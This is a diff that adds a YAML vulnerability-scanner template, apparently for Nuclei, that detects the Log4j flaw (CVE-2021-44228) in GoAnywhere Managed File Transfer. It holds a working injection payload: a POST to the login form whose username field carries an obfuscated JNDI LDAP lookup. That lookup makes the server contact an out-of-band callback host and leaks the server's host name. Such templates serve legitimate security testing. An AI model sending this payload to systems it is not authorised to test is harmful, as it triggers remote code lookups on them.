@@ -1,0 +1,48 @@
+id: goanywhere-mft-log4j-rce
+info:
+  name: GoAnywhere Managed File Transfer - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - jndi
+  - log4j
+  - rce
+  - oast
+  - goanywhere
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET /goanywhere/auth/Login.xhtml HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - 'POST /goanywhere/auth/Login.xhtml HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/goanywhere/auth/Login.xhtml
+
+
+    formPanel%3AloginGrid%3Aname=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.name.{{interactsh-url}}}&formPanel%3AloginGrid%3Avalue_hinput=pass&formPanel%3AloginGrid%3Avalue={{view}}}&formPanel%3AloginGrid%3AloginButton=&loginForm_SUBMIT=1&javax.faces.ViewState={{view}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
